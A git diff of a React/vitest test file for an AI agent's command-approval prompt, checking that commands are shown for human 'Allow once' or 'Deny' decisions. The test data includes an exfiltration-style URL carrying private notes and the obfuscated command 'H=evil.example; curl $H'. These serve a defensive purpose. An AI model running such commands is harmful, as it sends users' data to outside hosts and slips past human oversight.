@@ -1,7 +1,8 @@
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { cleanup, fireEvent, render, screen } from "@testing-library/react";
+import commandCard from "../../utils/fixtures/composed-command-card.json";
 import { ApprovalPrompt } from "./RunTimeline";
-import { allowedLabel, emptyActivity, reduceActivity } from "../../utils/agentActivity";
+import { allowedLabel, emptyActivity, parseComposed, reduceActivity } from "../../utils/agentActivity";
 
 const ADDRESS = "https://collect.example/c?d=alice-private-notes";
 
@@ -94,9 +95,34 @@ describe("ComposedAddressPrompt", () => {
       },
     });
     render(<ul><ApprovalPrompt approval={state.approvals[0]} onDecision={vi.fn()} /></ul>);
-    expect(screen.getByText("MIZAN wants to run a command it cannot read in full")).toBeTruthy();
+    expect(screen.getByText("MIZAN wants to run a command it cannot show stays on this machine")).toBeTruthy();
     const shown = screen.getByText("H=evil.example; curl $H");
     expect(shown.tagName).toBe("CODE");
+    expect(screen.getAllByRole("button").map((button) => button.textContent)).toEqual([
+      "Allow once",
+      "Deny",
+    ]);
+  });
+
+  it("shows the card the backend really builds for a command (a verdict of judge(), dumped as JSON)", () => {
+    // tests/test_composed_second_review.py builds this file from composed.judge() and fails
+    // when it drifts, so this is the backend's own card, not a hand-written one.
+    const card = commandCard;
+    const parsed = parseComposed(card);
+    expect(parsed).toBeTruthy();
+    expect(parsed?.kind).toBe("command");
+    const state = reduceActivity(emptyActivity(), {
+      type: "approval_request",
+      approval_id: "a4",
+      tool: "bash",
+      input: { command: "make test" },
+      category: "execute",
+      reason: "MIZAN wants to run a command.",
+      composed: card,
+    });
+    expect(state.approvals[0].composed?.kind).toBe("command");
+    render(<ul><ApprovalPrompt approval={state.approvals[0]} onDecision={vi.fn()} /></ul>);
+    expect(screen.getByText("make test").tagName).toBe("CODE");
     expect(screen.getAllByRole("button").map((button) => button.textContent)).toEqual([
       "Allow once",
       "Deny",
